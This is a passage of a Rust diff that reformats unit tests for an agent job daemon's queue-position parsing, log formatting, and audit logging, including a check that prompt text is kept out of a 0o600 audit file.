-        assert!(snap.contains("Status: queued (position #3)") || snap.contains("queued (#3)"), "{snap}");
+        assert!(
+            snap.contains("Status: queued (position #3)") || snap.contains("queued (#3)"),
+            "{snap}"
+        );
     }
 
     #[test]
     fn the_queue_position_reads_from_either_place() {
         assert_eq!(queue_position(&json!({"queuePosition": 2})), Some(2));
-        assert_eq!(queue_position(&json!({"labels": {LABEL_QUEUE_POSITION: "7"}})), Some(7));
-        assert_eq!(queue_position(&json!({"labels": {LABEL_QUEUE_POSITION: "soon"}})), None);
+        assert_eq!(
+            queue_position(&json!({"labels": {LABEL_QUEUE_POSITION: "7"}})),
+            Some(7)
+        );
+        assert_eq!(
+            queue_position(&json!({"labels": {LABEL_QUEUE_POSITION: "soon"}})),
+            None
+        );
         assert_eq!(queue_position(&json!({"queuePosition": "x"})), None);
         assert!(label_notes(&json!({"labels": {}})).is_empty());
-        assert_eq!(label_notes(&json!({"labels": {LABEL_QUEUED: "true"}})), ["queued".to_owned()]);
+        assert_eq!(
+            label_notes(&json!({"labels": {LABEL_QUEUED: "true"}})),
+            ["queued".to_owned()]
+        );
         // A missing field is an absent field, never a panic on a non-object.
         assert_eq!(first_str(&json!({"a": [1, 2]}), &["a/b"]), "");
-        assert_eq!(first_str(&json!({"routing": {"defaultProvider": "qoder"}}), &["defaultProvider", "routing/defaultProvider"]), "qoder");
+        assert_eq!(
+            first_str(
+                &json!({"routing": {"defaultProvider": "qoder"}}),
+                &["defaultProvider", "routing/defaultProvider"]
+            ),
+            "qoder"
+        );
     }
 
     #[test]
@@ -3588,8 +4443,14 @@ mod tests {
         let v = json!({"job": {"id": "la-r1-qoder", "attemptId": "la-r1-qoder-1", "state": "done", "lane": "qoder"},
             "logPath": "/var/lib/lucina-agentd/work/la-r1-qoder.log", "log": "cargo test\nall green\n"});
         let t = work_logs_text(&v, 200);
-        assert!(t.starts_with("job la-r1-qoder · state done · lane qoder · run la-r1-qoder-1"), "{t}");
-        assert!(t.contains("logPath /var/lib/lucina-agentd/work/la-r1-qoder.log"), "{t}");
+        assert!(
+            t.starts_with("job la-r1-qoder · state done · lane qoder · run la-r1-qoder-1"),
+            "{t}"
+        );
+        assert!(
+            t.contains("logPath /var/lib/lucina-agentd/work/la-r1-qoder.log"),
+            "{t}"
+        );
         assert!(t.contains("last 200 line(s):"), "{t}");
         assert!(t.ends_with("all green"), "{t}");
         // A job on its own, a log given as lines, and an empty one.
@@ -3610,11 +4471,20 @@ mod tests {
         let mut args = JsonObject::new();
         args.insert("prompt".into(), json!("deploy the secret sauce"));
         args.insert("agent_id".into(), json!("abc"));
-        audit(dir.path(), "agent_send", &caller(0), &args, Ok(Some("abc-full")));
+        audit(
+            dir.path(),
+            "agent_send",
+            &caller(0),
+            &args,
+            Ok(Some("abc-full")),
+        );
         audit(dir.path(), "agent_run", &caller(1), &args, Err("depth"));
         let raw = std::fs::read_to_string(dir.path().join(AUDIT_FILE)).unwrap();
         assert!(!raw.contains("secret sauce"));
-        let lines: Vec<Value> = raw.lines().map(|l| serde_json::from_str(l).unwrap()).collect();
+        let lines: Vec<Value> = raw
+            .lines()
+            .map(|l| serde_json::from_str(l).unwrap())
+            .collect();
         assert_eq!(lines.len(), 2);
         assert_eq!(lines[0]["target"], "abc-full");
         assert_eq!(lines[0]["promptChars"], 23);
@@ -3622,7 +4492,11 @@ mod tests {
         assert_eq!(lines[1]["depth"], 1);
         assert_eq!(lines[1]["target"], "abc");
         use std::os::unix::fs::PermissionsExt;
-        let mode = std::fs::metadata(dir.path().join(AUDIT_FILE)).unwrap().permissions().mode() & 0o777;
+        let mode = std::fs::metadata(dir.path().join(AUDIT_FILE))
+            .unwrap()
+            .permissions()
+            .mode()
+            & 0o777;
         assert_eq!(mode, 0o600);
     }
 }
